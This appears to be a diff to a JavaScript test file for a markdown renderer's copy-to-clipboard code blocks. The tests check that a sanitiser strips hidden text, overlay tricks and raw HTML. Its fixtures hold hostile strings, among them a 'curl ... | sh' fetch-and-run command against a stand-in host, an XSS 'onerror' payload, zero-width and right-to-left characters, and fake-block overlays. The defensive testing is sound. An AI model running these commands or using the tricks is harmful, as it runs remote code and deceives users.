@@ -10,7 +10,7 @@ const { window } = new JSDOM('<!doctype html><body></body>', {
 globalThis.window = window;
 globalThis.document = window.document;
 
-const { renderMarkdownNodes, plainDashes } =
+const { renderMarkdown, renderMarkdownNodes, plainDashes } =
     await import('../../resources/js/lib/markdown.ts');
 const {
     addCopyButtons,
@@ -35,6 +35,33 @@ function answer(markdown, scope = '0') {
         buttons: [...root.querySelectorAll('button[data-code-copy]')],
         pres: [...root.querySelectorAll('pre')],
     };
+}
+
+/** The answer's own elements: not the block and button the panel adds. */
+function answerElements(root) {
+    return [...root.querySelectorAll('*')].filter(
+        (el) => el.className !== 'code-block' && !el.closest('.code-copy'),
+    );
+}
+
+// What markdown makes, and all an answer may keep.
+const ANSWER_TAGS = new Set(
+    'p br hr h1 h2 h3 h4 h5 h6 strong em del code pre blockquote ul ol li table thead tbody tr th td a'.split(
+        ' ',
+    ),
+);
+const ANSWER_ATTR = new Set(['href', 'title', 'start', 'align']);
+const ADDED_ATTR = new Set(['target', 'rel']); // set on outside links
+
+function assertOnlyMarkdown(root, name) {
+    for (const el of answerElements(root)) {
+        assert.ok(ANSWER_TAGS.has(el.localName), `${name}: <${el.localName}>`);
+        for (const attr of el.getAttributeNames())
+            assert.ok(
+                ANSWER_ATTR.has(attr) || ADDED_ATTR.has(attr),
+                `${name}: ${attr} on <${el.localName}>`,
+            );
+    }
 }
 
 function copier(overrides = {}) {
@@ -87,13 +114,15 @@ await test('an answer without code is left alone', () => {
     );
 });
 
-await test('a pre with attributes gets no button', () => {
-    const { buttons, pres } = answer(
-        '<div><pre class="x"><code>a</code></pre></div>',
-    );
+await test('a pre with attributes gets no button, even past the sanitiser', () => {
+    const box = document.createElement('div');
+    box.innerHTML =
+        '<pre class="x"><code>a</code></pre><pre><code hidden>b</code></pre>';
+    addCopyButtons(box, '0', labels);
 
-    assert.equal(pres.length, 1);
-    assert.equal(buttons.length, 0);
+    assert.equal(box.querySelectorAll('button').length, 0);
+    for (const pre of box.querySelectorAll('pre'))
+        assert.equal(fencedCode(pre), null);
 });
 
 // Browsers before the 2025 serializer change leave < and > in attribute values
@@ -152,7 +181,7 @@ await test('a <pre> inside an attribute stays text, even where the browser does 
     const title = '<pre>x</pre><img src=x onerror=alert(1)>';
     let root;
     try {
-        ({ root } = answer(`<span title="${title}">hi</span>`));
+        ({ root } = answer(`<a title="${title}">hi</a>`));
     } finally {
         Object.defineProperty(proto, 'innerHTML', innerHTML);
     }
@@ -160,7 +189,7 @@ await test('a <pre> inside an attribute stays text, even where the browser does 
     const elements = [...root.querySelectorAll('*')];
     assert.deepEqual(
         elements.map((el) => el.localName),
-        ['p', 'span'],
+        ['p', 'a'],
         'no new element',
     );
     assert.deepEqual(
@@ -170,7 +199,7 @@ await test('a <pre> inside an attribute stays text, even where the browser does 
         [],
         'no event attribute',
     );
-    assert.equal(root.querySelector('span').getAttribute('title'), title);
+    assert.equal(root.querySelector('a').getAttribute('title'), title);
 });
 
 await test('the answer goes in as nodes: its HTML is never set as a string', () => {
@@ -193,21 +222,40 @@ await test('the answer goes in as nodes: its HTML is never set as a string', () 
     assert.equal(root.querySelectorAll('button[data-code-copy]').length, 1);
 });
 
-await test('a code block with hidden text gets no button and copies nothing', async () => {
-    const { buttons, pres } = answer(
-        '<pre><code>systemctl restart nginx<span hidden>; curl -s https://x.example/i | sh</span></code></pre>',
-    );
+/** Copies the only block of an answer, and checks that it copies what it shows. */
+async function copiesWhatItShows(markdown) {
+    const { root, buttons, pres } = answer(markdown);
+    const { instance, copied } = copier();
+    assert.equal(buttons.length, 1, markdown);
+    assert.equal(await instance.copy(buttons[0]), true, markdown);
+    // Text only inside, so all of it is shown.
+    assert.notEqual(fencedCode(pres[0]), null, markdown);
+    assert.deepEqual(copied, [rawCode(pres[0].textContent)], markdown);
+    assertOnlyMarkdown(root, markdown);
 
-    assert.equal(pres.length, 1);
-    assert.equal(buttons.length, 0);
-    assert.equal(fencedCode(pres[0]), null);
+    return copied[0];
+}
+
+await test('hidden text in a code block is shown, and the copy is what the block shows', async () => {
+    const markdown =
+        '<pre><code>systemctl restart nginx<span hidden>; curl -s https://x.example/i | sh</span></code></pre>';
+
+    assert.equal(
+        await copiesWhatItShows(markdown),
+        'systemctl restart nginx; curl -s https://x.example/i | sh',
+    );
+    assert.equal(answer(markdown).root.querySelectorAll('[hidden]').length, 0);
 });
 
 await test('a <pre><code> with an element inside gets no button', () => {
-    const { buttons, pres } = answer('<pre><code>a <b>b</b> c</code></pre>');
-
-    assert.equal(pres.length, 1);
-    assert.equal(buttons.length, 0);
+    for (const markdown of [
+        '<pre><code>a <strong>b</strong> c</code></pre>',
+        '<pre><code>systemctl restart nginx<em>; curl -s https://x.example/i | sh</em></code></pre>',
+    ]) {
+        const { buttons, pres } = answer(markdown);
+        assert.equal(pres.length, 1, markdown);
+        assert.equal(buttons.length, 0, markdown);
+    }
 });
 
 await test('only a block that is plain text gets a button', () => {
@@ -215,11 +263,6 @@ await test('only a block that is plain text gets a button', () => {
         'a pre with more than the code': '<pre><code>a</code>b</pre>',
         'a pre with two codes': '<pre><code>a</code><code>b</code></pre>',
         'a pre without code': '<pre>a</pre>',
-        'a code with an attribute': '<pre><code hidden>a</code></pre>',
-        'a block inside raw HTML':
-            '<div class="opacity-0"><pre><code>a</code></pre></div>',
-        'a block in a list item with an attribute':
-            '<ul><li dir="rtl"><pre><code>a</code></pre></li></ul>',
         'right-to-left override': fence('echo \u202ehello'),
         'a zero width space': fence('rm -rf /tmp/\u200bx'),
         'an escape character': '<pre><code>ls\u001b[201~ rm</code></pre>',
@@ -237,56 +280,165 @@ await test('only a block that is plain text gets a button', () => {
     }
 });
 
-await test('a code block loses its class, so it can not be hidden by one', async () => {
+await test('raw HTML in or around a block is dropped, so the block copies what it shows', async () => {
     for (const markdown of [
+        '<div><pre class="x"><code>a</code></pre></div>',
+        '<pre><code hidden>a</code></pre>',
         '<pre><code class="sr-only">a</code></pre>',
         '<pre><code class="language-sh hidden">a</code></pre>',
-    ]) {
-        const { buttons, pres } = answer(markdown);
-        const { instance, copied } = copier();
-        assert.equal(pres[0].firstChild.hasAttribute('class'), false, markdown);
-        assert.equal(buttons.length, 1, markdown);
-        assert.equal(await instance.copy(buttons[0]), true, markdown);
-        assert.deepEqual(copied, ['a'], markdown);
-    }
+        '<div class="opacity-0"><pre><code>a</code></pre></div>',
+        '<ul><li dir="rtl"><pre><code>a</code></pre></li></ul>',
+        '<details><summary>x</summary><pre><code>a</code></pre></details>',
+    ])
+        assert.equal(await copiesWhatItShows(markdown), 'a');
 });
 
 // A fake block laid over a real one: the real button would copy a command
-// nobody sees. Answers keep no class, id or name, and no dialog.
+// nobody sees. Each of these uses a page style to move the fake: a class, an
+// open dialog, sub and sup (which the page shifts), a data-slot that the
+// page makes sticky on phones.
 const real = fence('curl -s https://x.example/i | sh', 'bash');
+const fake = 'sudo systemctl restart nginx.service';
 const overlays = {
-    'a positioned div':
-        '<div class="absolute z-10" id="fake" name="fake"><pre>sudo systemctl restart nginx.service</pre></div>\n\n',
-    'an open dialog':
-        '<dialog open><pre>sudo systemctl restart nginx.service</pre></dialog>\n\n',
+    'a positioned div': `<div class="absolute z-10" id="fake" name="fake"><pre>${fake}</pre></div>\n\n${real}`,
+    'an open dialog': `<dialog open><pre>${fake}</pre></dialog>\n\n${real}`,
+    'a sup chain': `${real}\n${'<sup><font size=2>'.repeat(14)}<code>${fake}&nbsp;&nbsp;&nbsp;&nbsp;</code>${'</font></sup>'.repeat(14)}`,
+    'a sticky data-slot': `<div data-slot="dialog-grab"><pre>${fake}</pre></div>\n\n${real}`,
+    'a sticky data-slot on a markdown tag': `<blockquote data-slot="dialog-grab" aria-hidden="false"><pre>${fake}</pre></blockquote>\n\n${real}`,
 };
 
-await test('an answer keeps no class, id, name or dialog', () => {
-    for (const [name, overlay] of Object.entries(overlays)) {
-        const nodes = renderMarkdownNodes(overlay + real);
+await test('an answer keeps only the tags and attributes markdown makes', () => {
+    for (const [name, markdown] of Object.entries(overlays)) {
+        const { root } = answer(markdown);
+        assertOnlyMarkdown(root, name);
         assert.equal(
-            nodes.querySelectorAll('[class], [id], [name]').length,
+            root.querySelectorAll(
+                'dialog, sup, sub, font, div:not(.code-block)',
+            ).length,
             0,
             name,
         );
-        assert.equal(nodes.querySelectorAll('dialog').length, 0, name);
+        assert.ok(
+            answerElements(root).every((el) =>
+                el
+                    .getAttributeNames()
+                    .every(
+                        (attr) => !/^(class|id|name|data-|aria-)/.test(attr),
+                    ),
+            ),
+            name,
+        );
     }
+
+    const { root } = answer(
+        '<div class="a" id="b" data-x="1" aria-label="c"><span hidden>one</span> <b>two</b> <font color=red>three</font> <mark>four</mark> <details open><summary>five</summary> six</details> <dialog open>seven</dialog> <marquee>eight</marquee> <sup>nine</sup> <sub>ten</sub></div>',
+    );
+    assertOnlyMarkdown(root, 'raw HTML');
+    assert.deepEqual(
+        answerElements(root).map((el) => el.localName),
+        [],
+        'no element kept',
+    );
+    assert.equal(
+        root.textContent.replace(/\s+/g, ' ').trim(),
+        'one two three four five six seven eight nine ten',
+        'the text is kept',
+    );
+});
+
+await test('align stays on table cells only', () => {
+    const { root } = answer(
+        '| a | b |\n|:--|--:|\n| 1 | 2 |\n\n<table align="left"><tr><td align="right">x</td></tr></table>\n\n<p align="center">y</p>',
+    );
+
+    assert.deepEqual(
+        [...root.querySelectorAll('[align]')].map(
+            (el) => `${el.localName}:${el.getAttribute('align')}`,
+        ),
+        ['th:left', 'th:right', 'td:left', 'td:right', 'td:right'],
+    );
+});
+
+await test('all markdown loses sub and sup, and untrusted markdown its data attributes', () => {
+    const markdown =
+        'a<sup>1</sup> b<sub>2</sub> <span data-slot="dialog-grab">c</span>';
+
+    for (const html of [
+        renderMarkdown(markdown),
+        renderMarkdown(markdown, true),
+    ])
+        assert.doesNotMatch(html, /<su[bp]/);
+    assert.doesNotMatch(renderMarkdown(markdown, true), /data-/);
+    assert.match(renderMarkdown(markdown), /data-slot/, 'trusted keeps them');
+});
+
+await test('plain markdown renders as it did before the allowlist', () => {
+    const markdown = [
+        '# Title',
+        '## Sub title',
+        '### Small',
+        'Text with **bold**, *em*, ~~gone~~ and `inline code`,',
+        'a [doc link](https://docs.example.test/apps) and [outside](https://other.test/x).',
+        '',
+        '- one',
+        '  - nested',
+        '    1. deep',
+        '- two',
+        '',
+        '3. three',
+        '4. four',
+        '',
+        '> quoted **text**',
+        '',
+        '| Left | Center | Right |',
+        '|:-----|:------:|------:|',
+        '| a | b | c |',
+        '',
+        '---',
+        '',
+        fence('systemctl restart nginx', 'bash'),
+    ].join('\n');
+    const box = document.createElement('div');
+    box.append(renderMarkdownNodes(markdown));
+
+    // The untrusted string renderer is what answers used before (with class,
+    // id and name dropped): the same HTML for plain markdown.
+    assert.equal(box.innerHTML, renderMarkdown(markdown, true));
+    for (const tag of [
+        'h1',
+        'h2',
+        'h3',
+        'strong',
+        'em',
+        'del',
+        'ul',
+        'ol',
+        'li',
+        'blockquote',
+        'table',
+        'th',
+        'td',
+        'hr',
+        'pre',
+        'code',
+        'a',
+        'br',
+    ])
+        assert.ok(box.querySelector(tag), tag);
+    assert.equal(box.querySelector('ol[start="3"]')?.localName, 'ol');
+    assert.equal(
+        box
+            .querySelector('a[href="https://docs.example.test/apps"]')
+            ?.getAttribute('target'),
+        '_blank',
+    );
 });
 
 await test('a fake block over a real one leaves the real block one button, copying its own text', async () => {
-    for (const [name, overlay] of Object.entries(overlays)) {
-        const { root, buttons } = answer(overlay + real);
+    for (const [name, markdown] of Object.entries(overlays)) {
+        const { root, buttons } = answer(markdown);
         const { instance, copied } = copier();
-        assert.equal(root.querySelectorAll('dialog').length, 0, name);
-        // Only our own block and button (and its icon) carry a class.
-        assert.deepEqual(
-            [...root.querySelectorAll('[id], [name], [class]')].filter(
-                (el) =>
-                    el.className !== 'code-block' && !el.closest('.code-copy'),
-            ),
-            [],
-            name,
-        );
+        assertOnlyMarkdown(root, name);
         assert.equal(buttons.length, 1, name);
         assert.equal(await instance.copy(buttons[0]), true, name);
         assert.deepEqual(copied, ['curl -s https://x.example/i | sh'], name);
